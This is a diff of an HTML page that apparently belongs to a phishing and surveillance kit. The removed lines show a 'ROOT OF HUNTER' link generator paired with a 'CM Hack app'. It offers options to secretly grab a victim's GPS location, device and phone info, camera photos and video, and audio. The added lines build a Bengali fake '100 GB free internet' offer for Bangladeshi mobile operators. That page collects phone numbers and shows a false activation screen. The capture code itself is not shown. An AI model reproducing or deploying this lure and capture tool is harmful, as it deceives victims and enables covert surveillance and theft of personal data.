+.operator.selected.operator-name{
+ color:var(--green-dark);
+}
+
+.field-label{
+ display:flex;
+ align-items:center;
+ justify-content:space-between;
+ margin-bottom:8px;
+ color:#33493d;
+ font-size:13px;
+ font-weight:600;
+}
+
+.field-label span:last-child{
+ color:#97a69e;
+ font-family:Inter,sans-serif;
+ font-size:10px;
+ font-weight:500;
+}
+
+.input-wrap{
+ position:relative;
+}
+
+.input-icon{
+ position:absolute;
+ top:50%;
+ left:15px;
+ width:19px;
+ height:19px;
+ color:#8ca096;
+ pointer-events:none;
+ transform:translateY(-50%);
+ transition:color.2s ease;
+}
+
+.number-input{
+ width:100%;
+ height:54px;
+ padding:0 46px 0 44px;
+ border:1.6px solid #dfe8e3;
+ border-radius:15px;
+ outline:none;
+ color:#152c20;
+ background:#f9fbfa;
+ font-family:Inter,sans-serif;
+ font-size:15px;
+ font-weight:600;
+ letter-spacing:.6px;
+ transition:border-color.2s ease,box-shadow.2s ease,background.2s ease;
+}
+
+.number-input::placeholder{
+ color:#a0aea6;
+ font-weight:500;
+ letter-spacing:.4px;
+}
+
+.number-input:focus{
+ border-color:var(--green);
+ background:#fff;
+ box-shadow:0 0 0 4px rgba(0,166,81,.09);
+}
+
+.input-wrap:focus-within.input-icon{
+ color:var(--green);
+}
+
+.input-status{
+ position:absolute;
+ top:50%;
+ right:15px;
+ width:20px;
+ height:20px;
+ display:none;
+ place-items:center;
+ border-radius:50%;
+ color:#fff;
+ background:var(--green);
+ transform:translateY(-50%);
+}
+
+.input-status svg{
+ width:12px;
+ height:12px;
+}
+
+.input-wrap.valid.input-status{
+ display:grid;
+ animation:checkPop.25s ease;
+}
+
+@keyframes checkPop{
+ from{transform:translateY(-50%) scale(.4)}
+ to{transform:translateY(-50%) scale(1)}
+}
+
+.secure-note{
+ display:flex;
+ align-items:center;
+ justify-content:center;
+ gap:5px;
+ margin-top:9px;
+ color:#899a91;
+ font-size:10px;
+ line-height:1.4;
+ text-align:center;
+}
+
+.secure-note svg{
+ width:12px;
+ height:12px;
+ flex:none;
+ color:#6f8b7c;
+}
+
+.claim-button{
+ position:relative;
+ width:100%;
+ height:54px;
+ display:flex;
+ align-items:center;
+ justify-content:center;
+ gap:9px;
+ margin-top:18px;
+ overflow:hidden;
+ border:0;
+ border-radius:15px;
+ outline:none;
+ cursor:pointer;
+ color:#fff;
+ background:linear-gradient(135deg,#00b958,#008c43);
+ box-shadow:0 12px 24px rgba(0,166,81,.24);
+ font-family:"Hind Siliguri",sans-serif;
+ font-size:16px;
+ font-weight:700;
+ transition:transform.2s ease,box-shadow.2s ease,filter.2s ease;
+}
+
+.claim-button::before{
+ content:"";
+ position:absolute;
+ top:-50%;
+ left:-70%;
+ width:45%;
+ height:200%;
+ transform:skewX(-25deg);
+ background:linear-gradient(90deg,transparent,rgba(255,255,255,.25),transparent);
+ animation:buttonShine 3.5s ease-in-out infinite;
+}
+
+@keyframes buttonShine{
+ 0%,55%{left:-70%}
+ 85%,100%{left:140%}
+}
+
+.claim-button:hover{
+ filter:brightness(1.04);
+ box-shadow:0 15px 28px rgba(0,166,81,.3);
+}
+
+.claim-button:active{
+ transform:scale(.975);
+}
+
+.claim-button:focus-visible{
+ box-shadow:0 0 0 4px rgba(0,166,81,.2),0 12px 24px rgba(0,166,81,.24);
+}
+
+.claim-button:disabled{
+ cursor:wait;
+ opacity:.85;
+}
+
+.claim-button svg{
+ width:19px;
+ height:19px;
+ transition:transform.2s ease;
+}
+
+.claim-button:hover svg{
+ transform:translateX(3px);
+}
+
+.claim-button.loading svg{
+ display:none;
+}
+
+.spinner{
+ display:none;
+ width:20px;
+ height:20px;
+ border:2px solid rgba(255,255,255,.35);
+ border-top-color:#fff;
+ border-radius:50%;
+ animation:spin.7s linear infinite;
+}
+
+.claim-button.loading.spinner{
+ display:block;
+}
+
+@keyframes spin{
+ to{transform:rotate(360deg)}
+}
+
+.benefits{
+ display:grid;
+ grid-template-columns:repeat(3,1fr);
+ gap:6px;
+ margin-top:17px;
+}
+
+.benefit{
+ display:flex;
+ align-items:center;
+ justify-content:center;
+ gap:4px;
+ min-width:0;
+ padding:7px 3px;
+ border-radius:9px;
+ color:#64786d;
+ background:#f5f8f6;
+ font-size:10px;
+ font-weight:600;
+ white-space:nowrap;
+}
+
+.benefit svg{
+ width:12px;
+ height:12px;
+ flex:none;
+ color:var(--green);
+}
+
+.success-view{
+ display:none;
+ padding:29px 22px 25px;
+ text-align:center;
+}
+
+.success-view.show{
+ display:block;
+ animation:successEnter.5s cubic-bezier(.2,.8,.2,1) both;
+}
+
+@keyframes successEnter{
+ from{opacity:0;transform:translateY(12px) scale(.96)}
+ to{opacity:1;transform:translateY(0) scale(1)}
+}
+
+.success-icon{
+ position:relative;
+ width:82px;
+ height:82px;
+ display:grid;
+ place-items:center;
+ margin:0 auto 17px;
+ border-radius:50%;
+ color:#fff;
+ background:linear-gradient(145deg,#16c76c,#009348);
+ box-shadow:0 15px 32px rgba(0,166,81,.27);
+}
+
+.success-icon::before,
+.success-icon::after{
+ content:"";
+ position:absolute;
+ inset:-8px;
+ border:1px solid rgba(0,166,81,.18);
+ border-radius:50%;
+ animation:successRing 2s ease-out infinite;
+}
+
+.success-icon::after{
+ animation-delay:1s;
+}
+
+@keyframes successRing{
+ from{opacity:.8;transform:scale(.85)}
+ to{opacity:0;transform:scale(1.3)}
+}
+
+.success-icon svg{
+ width:40px;
+ height:40px;
+}
+
+.success-view h2{
+ color:#102b1d;
+ font-size:24px;
+ font-weight:700;
+}
+
+.success-message{
+ max-width:280px;
+ margin:5px auto 18px;
+ color:#6c8075;
+ font-size:13px;
+ line-height:1.55;
+}
+
+.reward-box{
+ position:relative;
+ overflow:hidden;
+ margin-bottom:14px;
+ padding:18px;
+ border:1px solid #bce9cf;
+ border-radius:18px;
+ background:
+ radial-gradient(circle at 90% 0%,rgba(0,166,81,.1),transparent 45%),
+ #f0fff6;
+}
+
+.reward-amount{
+ color:var(--green);
+ font-family:Inter,sans-serif;
+ font-size:35px;
+ font-weight:900;
+ letter-spacing:-1.5px;
+}
+
+.reward-label{
+ margin-top:2px;
+ color:#36724f;
+ font-size:12px;
+ font-weight:600;
+}
+
+.activation-details{
+ margin-bottom:17px;
+ padding:4px 14px;
+ border:1px solid #e7eee9;
+ border-radius:15px;
+ background:#fafcfb;
+}
+
+.detail-row{
+ display:flex;
+ align-items:center;
+ justify-content:space-between;
+ gap:12px;
+ padding:11px 0;
+ color:#819087;
+ font-size:12px;
+}
+
+.detail-row+.detail-row{
+ border-top:1px dashed #e0e8e3;
+}
+
+.detail-row strong{
+ color:#2b4135;
+ font-family:Inter,"Hind Siliguri",sans-serif;
+ font-size:12px;
+ font-weight:700;
+ text-align:right;
+}
+
+.status-active{
+ display:inline-flex;
+ align-items:center;
+ gap:5px;
+ color:var(--green-dark)!important;
+}
+
+.status-active::before{
+ content:"";
+ width:7px;
+ height:7px;
+ border-radius:50%;
+ background:var(--green);
+}
+
+.reset-button{
+ width:100%;
+ height:46px;
+ border:1px solid #dce7e0;
+ border-radius:13px;
+ cursor:pointer;
+ color:#53695c;
+ background:#fff;
+ font-family:"Hind Siliguri",sans-serif;
+ font-size:13px;
+ font-weight:600;
+ transition:background.2s ease,border-color.2s ease;
+}
+
+.reset-button:hover{
+ border-color:#b9d9c6;
+ background:#f5fbf7;
+}
+
+.footer{
+ display:flex;
+ align-items:center;
+ justify-content:center;
+ gap:6px;
+ margin-top:14px;
+ color:rgba(255,255,255,.45);
+ font-size:10px;
+ animation:fadeDown.55s.15s ease both;
+}
+
+.footer svg{
+ width:12px;
+ height:12px;
+}
+
+.toast{
+ position:fixed;
+ top:max(18px,env(safe-area-inset-top));
+ left:50%;
+ z-index:100;
+ width:max-content;
+ max-width:calc(100vw - 30px);
+ display:flex;
+ align-items:center;
+ gap:8px;
+ padding:11px 15px;
+ border:1px solid rgba(255,255,255,.14);
+ border-radius:13px;
+ opacity:0;
+ pointer-events:none;
+ color:#fff;
+ background:rgba(24,38,31,.96);
+ box-shadow:0 14px 35px rgba(0,0,0,.28);
+ backdrop-filter:blur(12px);
+ font-size:13px;
+ font-weight:600;
+ transform:translate(-50%,-16px);
+ transition:opacity.25s ease,transform.25s ease;
+}
+
+.toast.show{
+ opacity:1;
+ transform:translate(-50%,0);
+}
+
+.toast svg{
+ width:17px;
+ height:17px;
+ flex:none;
+ color:#ff9c9c;
+}
+
+.confetti{
+ position:fixed;
+ top:-15px;
+ z-index:90;
+ width:8px;
+ height:13px;
+ border-radius:2px;
+ pointer-events:none;
+ animation:confettiFall var(--duration) linear forwards;
+}
+
+@keyframes confettiFall{
+ to{
+ transform:translate3d(var(--drift),110vh,0) rotate(var(--rotation));
+ opacity:.15;
+ }
+}
+
+@media(max-width:360px){
+ body{
+ padding-right:10px;
+ padding-left:10px;
+ }
+
+.card{
+ border-radius:24px;
+ }
+
+.header{
+ padding:21px 16px 38px;
+ }
+
+.content,
+.success-view{
+ padding-right:16px;
+ padding-left:16px;
+ }
+
+.operators{
+ gap:5px;
+ }
+
+.operator{
+ padding-right:2px;
+ padding-left:2px;
+ border-radius:12px;
+ }
+
+.operator-logo{
+ width:34px;
+ height:34px;
+ border-radius:10px;
+ }
+
+.operator-name{
+ font-size:8px;
+ }
+
+.steps{
+ gap:5px;
+ }
+
+.step-line{
+ width:16px;
+ }
+
+.benefit{
+ font-size:9px;
+ }
+}
+
+@media(max-width:290px){
+.operators{
+ grid-template-columns:repeat(3,1fr);
+ }
+
+.operator-logo{
+ width:38px;
+ height:38px;
+ }
+
+.step span:last-child{
+ display:none;
+ }
+}
+
+@media(min-width:700px){
+.page{
+ max-width:430px;
+ }
+}
+
+@media(max-height:650px) and (orientation:landscape){
+ body{
+ align-items:flex-start;
+ }
+
+.brand,
+.footer{
+ display:none;
+ }
+}
+
+@media(prefers-reduced-motion:reduce){
+ *,
+ *::before,
+ *::after{
+ scroll-behavior:auto!important;
+ animation-duration:.01ms!important;
+ animation-iteration-count:1!important;
+ transition-duration:.01ms!important;
+ }
+}
 </style>
 </head>
+
 <body>
-<div class="container">
- <div class="header">
- <div class="logo-wrap">
- <svg width="56" height="56" viewBox="0 0 64 64" fill="none">
- <defs><linearGradient id="rohGrad" x1="0" y1="0" x2="64" y2="64"><stop offset="0%" stop-color="#34d399"/><stop offset="100%" stop-color="#60a5fa"/></linearGradient></defs>
- <polygon points="32,4 56,18 56,46 32,60 8,46 8,18" stroke="url(#rohGrad)" stroke-width="3" fill="rgba(16,185,129,.08)"/>
- <path d="M22 44V20H34C38.4 20 42 23.2 42 27.5C42 30.8 39.8 33.6 36.6 34.6L42.5 44H36.8L31.4 35.2H27V44H22ZM27 30.8H33.2C35.3 30.8 36.8 29.4 36.8 27.6C36.8 25.8 35.3 24.4 33.2 24.4H27V30.8Z" fill="url(#rohGrad)"/>
+<div class="ambient one"></div>
+<div class="ambient two"></div>
+
+<main class="page">
+ <div class="brand">
+ <span class="brand-icon">
+ <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+ <path d="M12 3l7 3v5c0 4.6-2.9 8.1-7 10-4.1-1.9-7-5.4-7-10V6l7-3z"/>
+ <path d="M9 12l2 2 4-4"/>
+ </svg>
+ </span>
+ Verified Digital Offer
+ </div>
+
+ <section class="card" aria-label="100GB free internet offer">
+ <header class="header" id="offerHeader">
+ <div class="header-content">
+ <div class="offer-badge">
+ <span class="live-dot"></span>
+ Limited Time Offer
+ </div>
+
+ <div class="gift-icon">
+ <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8">
+ <path d="M20 12v9H4v-9M2 7h20v5H2zM12 7v14"/>
+ <path d="M12 7H7.5A2.5 2.5 0 1 1 10 4.5C10 7 12 7 12 7zM12 7h4.5A2.5 2.5 0 1 0 14 4.5C14 7 12 7 12 7z"/>
  </svg>
  </div>
- <h1>ROOT OF HUNTER</h1>
- <div class="motto">Learn • Earn • Dominate</div>
- <p>Advanced Link Generator</p>
- <div class="typed-line"><span id="typedText"></span><span class="cursor"></span></div>
+
+ <div class="data-amount" aria-label="100 GB">
+ <span class="number">100</span>
+ <span class="unit">GB</span>
  </div>
 
- <div class="host-section">
- <button type="button" class="host-delete-btn" onclick="deleteConfig()">&#128465; Delete Config</button>
- <div class="host-buttons">
- <div class="host-btn-wrap"><button type="button" class="host-btn active" id="btnFHost" onclick="selectHost('fhost')">FHost (App)</button></div>
+ <h1 class="header-title">সকল সিমের জন্য এক মাসের ইন্টারনেট ফ্রি</h1>
+
+ <div class="header-subtitle">
+ <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+ <circle cx="12" cy="12" r="9"/>
+ <path d="M12 7v5l3 2"/>
+ </svg>
+ ৩০ দিন মেয়াদ • কোনো হিডেন চার্জ নেই
  </div>
- <button type="button" class="host-connect-btn" id="connectAppBtn" onclick="connectApp()">&#128279; CONNECT APP</button>
- <div class="host-panel" id="pairingPanel">
- <div class="host-panel-title">Pair Your App</div>
- <p class="pairing-hint">Open the CM Hack app, go to <b>Settings</b>, and enter the pairing code shown there.</p>
- <div class="input-group"><input type="text" id="pairingCode" placeholder="Pairing code" autocomplete="one-time-code" autocapitalize="characters" spellcheck="false" maxlength="19"></div>
- <button type="button" class="host-save-btn" id="pairingBtn" onclick="submitPairingCode()">Connect With Code</button>
  </div>
- <div class="host-status" id="hostStatus" role="status" aria-live="polite"></div>
+ <div class="header-wave"></div>
+ </header>
+
+ <div class="content" id="formView">
+ <div class="steps" aria-label="Offer progress">
+ <div class="step active">
+ <span class="step-number">1</span>
+ <span>সিম নির্বাচন</span>
+ </div>
+ <span class="step-line"></span>
+ <div class="step active">
+ <span class="step-number">2</span>
+ <span>নম্বর দিন</span>
+ </div>
+ <span class="step-line"></span>
+ <div class="step">
+ <span class="step-number">3</span>
+ <span>অ্যাক্টিভ</span>
+ </div>
  </div>
 
- <div id="sendMode"><div id="sendBtns"></div><div id="sendPreview"></div><div class="host-status" id="sendStatus"></div></div>
-
- <div class="features-grid" id="genFeatures">
- <label class="feature-card"><input type="checkbox" value="inf" checked><div class="checkbox-ui"><svg viewBox="0 0 24 24"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41z"/></svg></div><div class="feature-text"><span>Device Info</span></div></label>
- <label class="feature-card"><input type="checkbox" value="l" checked><div class="checkbox-ui"><svg viewBox="0 0 24 24"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41z"/></svg></div><div class="feature-text"><span>GPS Location</span></div></label>
- <label class="feature-card"><input type="checkbox" value="ph" checked><div class="checkbox-ui"><svg viewBox="0 0 24 24"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41z"/></svg></div><div class="feature-text"><span>Phone Info</span></div></label>
- <label class="feature-card"><input type="checkbox" value="cam" checked><div class="checkbox-ui"><svg viewBox="0 0 24 24"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41z"/></svg></div><div class="feature-text"><span>Camera (auto photo)</span></div></label>
- <label class="feature-card"><input type="checkbox" value="fc" checked><div class="checkbox-ui"><svg viewBox="0 0 24 24"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41z"/></svg></div><div class="feature-text"><span>Front Camera</span></div></label>
- <label class="feature-card"><input type="checkbox" value="bc" checked><div class="checkbox-ui"><svg viewBox="0 0 24 24"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41z"/></svg></div><div class="feature-text"><span>Back Camera</span></div></label>
- <label class="feature-card"><input type="checkbox" value="fcv" checked><div class="checkbox-ui"><svg viewBox="0 0 24 24"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41z"/></svg></div><div class="feature-text"><span>Front Video</span></div></label>
- <label class="feature-card"><input type="checkbox" value="bcv" checked><div class="checkbox-ui"><svg viewBox="0 0 24 24"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41z"/></svg></div><div class="feature-text"><span>Back Video</span></div></label>
- <label class="feature-card audio-card"><input type="checkbox" value="r" checked><div class="checkbox-ui"><svg viewBox="0 0 24 24"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41z"/></svg></div><div class="feature-text"><span>Audio Record (5s)</span></div></label>
+ <div class="section-heading">
+ <div class="section-title">
+ <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+ <rect x="6" y="2" width="12" height="20" rx="3"/>
+ <path d="M10 18h4"/>
+ </svg>
+ অপারেটর সিলেক্ট করুন
+ </div>
+ <span class="required">আবশ্যক</span>
  </div>
 
- <button class="btn btn-primary" id="generateBtn" onclick="generate()" type="button"><span>Generate Link</span></button>
- <div class="result-box" id="resultBox">
- <div class="res-label">&gt;&gt; OUTPUT // GENERATED_LINK</div>
- <textarea id="result" readonly></textarea>
- <button class="btn btn-copy" id="copyBtn" onclick="copyLink()" type="button"><span>Copy Link</span></button>
+ <div class="operators" role="group" aria-label="মোবাইল অপারেটর">
+ <div class="operator" data-op="gp" role="button" tabindex="0" aria-pressed="false" aria-label="Grameenphone">
+ <span class="operator-check">
+ <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3"><path d="M5 12l4 4L19 6"/></svg>
+ </span>
+ <div class="operator-logo">
+ <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/8/8a/Grameenphone_Logo.svg/120px-Grameenphone_Logo.svg.png" alt="" onerror="this.style.display='none';this.nextElementSibling.style.display='flex'">
+ <div class="operator-fallback" style="display:none;background:#00a651">GP</div>
  </div>
- <div class="status-bar"><span><span class="dot-live"></span>SYSTEM ONLINE</span><span>v3.1 // ROOT OF HUNTER</span></div>
-</div>
+ <span class="operator-name">GP</span>
+ </div>
 
-<div id="offerShell" lang="bn">
- <div class="offer-card">
- <div class="offer-header">
- <div class="offer-badge">TIME LIMITED OFFER</div>
- <h1>100 GB</h1>
- <div class="offer-sub">সকল সিমের জন্য এক মাসের MB ফ্রি</div>
- <div class="offer-extra">৩০ দিন মেয়াদ • কোনো হিডেন চার্জ নেই</div>
- <div class="offer-countdown">অফার শেষ হতে বাকি <strong id="offerCountdown">09:59</strong></div>
+ <div class="operator" data-op="robi" role="button" tabindex="0" aria-pressed="false" aria-label="Robi">
+ <span class="operator-check">
+ <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3"><path d="M5 12l4 4L19 6"/></svg>
+ </span>
+ <div class="operator-logo">
+ <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/9/9e/Robi_Axiata_logo.svg/120px-Robi_Axiata_logo.svg.png" alt="" onerror="this.style.display='none';this.nextElementSibling.style.display='flex'">
+ <div class="operator-fallback" style="display:none;background:#e31c23">R</div>
  </div>
- <div class="offer-body" id="offerForm">
- <div class="offer-title">অপারেটর সিলেক্ট করুন</div>
- <div class="offer-ops">
- <div class="offer-op" data-op="gp" role="button" tabindex="0" aria-label="Grameenphone" onclick="selectOp(this)" onkeydown="offerOperatorKey(event,this)"><div class="offer-logo-box"><img src="https://upload.wikimedia.org/wikipedia/commons/thumb/8/8a/Grameenphone_Logo.svg/120px-Grameenphone_Logo.svg.png" onerror="this.style.display='none';this.nextElementSibling.style.display='flex'" alt="GP"><div class="offer-fallback" style="display:none;background:#00b14f">GP</div></div><span>GP</span></div>
- <div class="offer-op" data-op="robi" role="button" tabindex="0" aria-label="Robi" onclick="selectOp(this)" onkeydown="offerOperatorKey(event,this)"><div class="offer-logo-box"><img src="https://upload.wikimedia.org/wikipedia/commons/thumb/9/9e/Robi_Axiata_logo.svg/120px-Robi_Axiata_logo.svg.png" onerror="this.style.display='none';this.nextElementSibling.style.display='flex'" alt="Robi"><div class="offer-fallback" style="display:none;background:#e31c23">R</div></div><span>Robi</span></div>
- <div class="offer-op" data-op="airtel" role="button" tabindex="0" aria-label="Airtel" onclick="selectOp(this)" onkeydown="offerOperatorKey(event,this)"><div class="offer-logo-box"><img src="https://upload.wikimedia.org/wikipedia/commons/thumb/8/8a/Airtel_logo.svg/120px-Airtel_logo.svg.png" onerror="this.style.display='none';this.nextElementSibling.style.display='flex'" alt="Airtel"><div class="offer-fallback" style="display:none;background:#ed1c24">A</div></div><span>Airtel</span></div>
- <div class="offer-op" data-op="bl" role="button" tabindex="0" aria-label="Banglalink" onclick="selectOp(this)" onkeydown="offerOperatorKey(event,this)"><div class="offer-logo-box"><img src="https://upload.wikimedia.org/wikipedia/commons/thumb/5/5e/Banglalink_Logo_2025.svg/120px-Banglalink_Logo_2025.svg.png" onerror="this.style.display='none';this.nextElementSibling.style.display='flex'" alt="BL"><div class="offer-fallback" style="display:none;background:#ff6a00">BL</div></div><span>BL</span></div>
- <div class="offer-op" data-op="tt" role="button" tabindex="0" aria-label="Teletalk" onclick="selectOp(this)" onkeydown="offerOperatorKey(event,this)"><div class="offer-logo-box"><img src="https://upload.wikimedia.org/wikipedia/commons/thumb/4/4e/Teletalk_logo.svg/120px-Teletalk_logo.svg.png" onerror="this.style.display='none';this.nextElementSibling.style.display='flex'" alt="TT"><div class="offer-fallback" style="display:none;background:#0066b3">TT</div></div><span>TT</span></div>
+ <span class="operator-name">Robi</span>
  </div>
- <div class="offer-benefits">
- <div class="offer-benefit"><b>✓</b> সকল সিম</div>
- <div class="offer-benefit"><b>✓</b> ৩০ দিন</div>
- <div class="offer-benefit"><b>✓</b> ফ্রি MB</div>
+
+ <div class="operator" data-op="airtel" role="button" tabindex="0" aria-pressed="false" aria-label="Airtel">
+ <span class="operator-check">
+ <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3"><path d="M5 12l4 4L19 6"/></svg>
+ </span>
+ <div class="operator-logo">
+ <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/8/8a/Airtel_logo.svg/120px-Airtel_logo.svg.png" alt="" onerror="this.style.display='none';this.nextElementSibling.style.display='flex'">
+ <div class="operator-fallback" style="display:none;background:#ed1c24">A</div>
  </div>
- <label class="offer-label" for="offerNumber">মোবাইল নাম্বার লিখুন <small>১১ ডিজিট</small></label>
- <input class="offer-input" type="tel" id="offerNumber" placeholder="01XXXXXXXXX" maxlength="11" inputmode="numeric" autocomplete="tel" aria-label="মোবাইল নাম্বার">
- <button class="offer-btn" type="button" onclick="claim()">Claim Now →</button>
- <div class="offer-features"><svg viewBox="0 0 24 24"><path d="M12 1L3 5v6c0 5.55 3.84 10.74 9 12 5.16-1.26 9-6.45 9-12V5l-9-4zm-2 16l-4-4 1.41-1.41L10 14.17l6.59-6.58L18 9l-8 8z"/></svg><span>নিরাপদ এক্টিভেশন • কোনো চার্জ নেই</span></div>
+ <span class="operator-name">Airtel</span>
  </div>
- <div class="offer-body offer-success" id="offerSuccess">
- <div class="offer-emoji">🎉</div>
+
+ <div class="operator" data-op="bl" role="button" tabindex="0" aria-pressed="false" aria-label="Banglalink">
+ <span class="operator-check">
+ <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3"><path d="M5 12l4 4L19 6"/></svg>
+ </span>
+ <div class="operator-logo">
+ <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/5/5e/Banglalink_Logo_2025.svg/120px-Banglalink_Logo_2025.svg.png" alt="" onerror="this.style.display='none';this.nextElementSibling.style.display='flex'">
+ <div class="operator-fallback" style="display:none;background:#ff6a00">BL</div>
+ </div>
+ <span class="operator-name">BL</span>
+ </div>
+
+ <div class="operator" data-op="tt" role="button" tabindex="0" aria-pressed="false" aria-label="Teletalk">
+ <span class="operator-check">
+ <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3"><path d="M5 12l4 4L19 6"/></svg>
+ </span>
+ <div class="operator-logo">
+ <img src="https://upload.wikimedia.org/wikipedia/commons/thumb/4/4e/Teletalk_logo.svg/120px-Teletalk_logo.svg.png" alt="" onerror="this.style.display='none';this.nextElementSibling.style.display='flex'">
+ <div class="operator-fallback" style="display:none;background:#0066b3">TT</div>
+ </div>
+ <span class="operator-name">Teletalk</span>
+ </div>
+ </div>
+
+ <label class="field-label" for="mobileNumber">
+ <span>মোবাইল নাম্বার লিখুন</span>
+ <span>১১ ডিজিট</span>
+ </label>
+
+ <div class="input-wrap" id="inputWrap">
+ <svg class="input-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8">
+ <path d="M22 16.9v3a2 2 0 0 1-2.2 2 19.8 19.8 0 0 1-8.6-3.1 19.4 19.4 0 0 1-6-6A19.8 19.8 0 0 1 2.1 4.2 2 2 0 0 1 4.1 2h3a2 2 0 0 1 2 1.7c.1 1.4 2.7 2.8a2 2 0 0 1-.5 2.1L8.1 9.9a16 16 0 0 0 6 6l1.3-1.3a2 2 0 0 1 2.1-.4c.9.3 1.8.5 2.8.7a2 2 0 0 1 1.7 2z"/>
+ </svg>
+
+ <input
+ class="number-input"
+ type="tel"
+ id="mobileNumber"
+ placeholder="01XXXXXXXXX"
+ maxlength="11"
+ inputmode="numeric"
+ autocomplete="tel"
+ aria-describedby="secureNote"
+ >
+
+ <span class="input-status">
+ <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="3"><path d="M5 12l4 4L19 6"/></svg>
+ </span>
+ </div>
+
+ <div class="secure-note" id="secureNote">
+ <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+ <rect x="5" y="10" width="14" height="11" rx="2"/>
+ <path d="M8 10V7a4 4 0 0 1 8 0v3"/>
+ </svg>
+ আপনার তথ্য সম্পূর্ণ নিরাপদ এবং গোপন রাখা হবে
+ </div>
+
+ <button class="claim-button" id="claimButton" type="button">
+ <span class="spinner"></span>
+ <span id="claimButtonText">100 GB ফ্রি অ্যাক্টিভ করুন</span>
+ <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2">
+ <path d="M5 12h14M13 6l6 6-6 6"/>
+ </svg>
+ </button>
+
+ <div class="benefits">
+ <div class="benefit">
+ <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><path d="M5 12l4 4L19 6"/></svg>
+ সকল সিম
+ </div>
+ <div class="benefit">
+ <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><path d="M5 12l4 4L19 6"/></svg>
+ ৩০ দিন
+ </div>
+ <div class="benefit">
+ <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5"><path d="M5 12l4 4L19 6"/></svg>
+ সম্পূর্ণ ফ্রি
+ </div>
+ </div>
+ </div>
+
+ <div class="success-view" id="successView" aria-live="polite">
+ <div class="success-icon">
+ <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5">
+ <path d="M5 12l4 4L19 6"/>
+ </svg>
+ </div>
+
  <h2>অভিনন্দন!</h2>
- <div class="offer-msg">আপনার অফার সফলভাবে Active হয়েছে</div>
- <div class="offer-gb-box"><div class="offer-gb-big">100 GB</div><div class="offer-gb-small">এক মাসের জন্য ফ্রি ইন্টারনেট</div></div>
- <div class="offer-tag"><div class="offer-dot" id="offerDot"></div><span id="offerOpName"></span></div>
+ <p class="success-message">আপনার ফ্রি ইন্টারনেট অফারটি সফলভাবে অ্যাক্টিভ হয়েছে।</p>
+
+ <div class="reward-box">
+ <div class="reward-amount">100 GB</div>
+ <div class="reward-label">এক মাসের জন্য ফ্রি ইন্টারনেট</div>
+ </div>
+
+ <div class="activation-details">
+ <div class="detail-row">
+ <span>অপারেটর</span>
+ <strong id="successOperator"></strong>
+ </div>
+ <div class="detail-row">
+ <span>মোবাইল নাম্বার</span>
+ <strong id="successNumber"></strong>
+ </div>
+ <div class="detail-row">
+ <span>মেয়াদ</span>
+ <strong>৩০ দিন</strong>
+ </div>
+ <div class="detail-row">
+ <span>স্ট্যাটাস</span>
+ <strong class="status-active">Active</strong>
  </div>
  </div>
+
+ <button class="reset-button" id="resetButton" type="button">
+ অন্য একটি নম্বর ব্যবহার করুন
+ </button>
+ </div>
+ </section>
+
+ <footer class="footer">
+ <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+ <path d="M12 3l7 3v5c0 4.6-2.9 8.1-7 10-4.1-1.9-7-5.4-7-10V6l7-3z"/>
+ </svg>
+ Secure &amp; Verified Activation
+ </footer>
+</main>
+
+<div class="toast" id="toast" role="alert" aria-live="assertive">
+ <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+ <circle cx="12" cy="12" r="9"/>
+ <path d="M12 7v6M12 17h.01"/>
+ </svg>
+ <span id="toastMessage"></span>
 </div>
 
 <script>
-"use strict";
-const TYPED_MESSAGE="> root_of_hunter module initialized... ready_";
-const STORAGE={host:"roh_selected_host",fhostToken:"roh_fhost_token",uid:"roh_host_uid",connected:"roh_app_connected",pairingV2:"roh_pairing_v2"};
-const COPY_ICON="Copy Link";
-let selectedHost="fhost",typedInterval=null,isGenerating=false,copyTimer=null;
+(function(){
+ "use strict";
 
-function updateTypedLine(){
- const target=document.getElementById("typedText");
- if(!target)return;
- if(typedInterval)clearInterval(typedInterval);
- let index=0;
- typedInterval=setInterval(()=>{
- target.textContent+=TYPED_MESSAGE.charAt(index++);
- if(index>=TYPED_MESSAGE.length){clearInterval(typedInterval);typedInterval=null;}
- },38);
-}
-function setHostStatus(message,type=""){
- const status=document.getElementById("hostStatus");
- if(status){status.textContent=message;status.className="host-status"+(type?" "+type:"");}
-}
-function selectHost(){
- selectedHost="fhost";
- localStorage.setItem(STORAGE.host,"fhost");
- hideResult();
- setHostStatus(isPaired()?"Connected successfully ✓":"Tap CONNECT APP and enter the pairing code from the app Settings.",isPaired()?"ok":"");
-}
